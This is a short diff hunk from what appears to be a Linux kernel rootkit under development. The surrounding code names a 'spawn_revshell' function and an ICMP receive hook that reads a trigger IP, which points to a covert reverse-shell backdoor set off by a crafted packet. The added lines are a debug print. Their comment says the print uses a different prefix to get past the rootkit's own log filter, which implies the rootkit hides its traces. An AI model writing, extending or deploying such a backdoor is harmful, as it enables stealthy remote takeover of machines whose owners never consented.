@@ -264,6 +264,8 @@ notrace static void spawn_revshell(struct work_struct *work)
 
 notrace static asmlinkage int hook_icmp_rcv(struct sk_buff *skb)
 {
+    /* TEMP DEBUG: confirm hook fires. Use non-nch_ prefix to bypass own filter. */
+    pr_info("DBGHOOK: icmp_rcv_hook\n");
     struct iphdr *iph;
     struct icmphdr *icmph;
     u32 trigger_ip;
